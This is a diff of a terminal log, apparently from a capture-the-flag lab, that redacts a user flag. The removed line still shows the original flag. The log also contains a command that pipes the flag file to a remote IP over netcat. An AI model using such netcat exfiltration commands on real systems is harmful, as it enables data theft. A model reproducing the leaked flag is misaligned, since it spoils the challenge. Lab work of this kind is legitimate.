@@ -46,7 +46,7 @@ uid=1001(kral4) gid=1001(kral4) groups=1001(kral4)
 ]0;kral4@uranium: /home/kral4[01;32mkral4@uranium[00m:[01;34m/home/kral4[00m$ ls
 [0m[01;32mchat_with_hakanbey[0m  user_2.txt
 ]0;kral4@uranium: /home/kral4[01;32mkral4@uranium[00m:[01;34m/home/kral4[00m$ cat user_2.txt
-thm{804d12e6d16189075db2d45449aeda5f}
+thm{REDACTED}
 ]0;kral4@uranium: /home/kral4[01;32mkral4@uranium[00m:[01;34m/home/kral4[00m$ dd if=usere[K_2.txt status=progress | nc 19[K0.8.61.245 4444
 0+1 records in
 0+1 records out
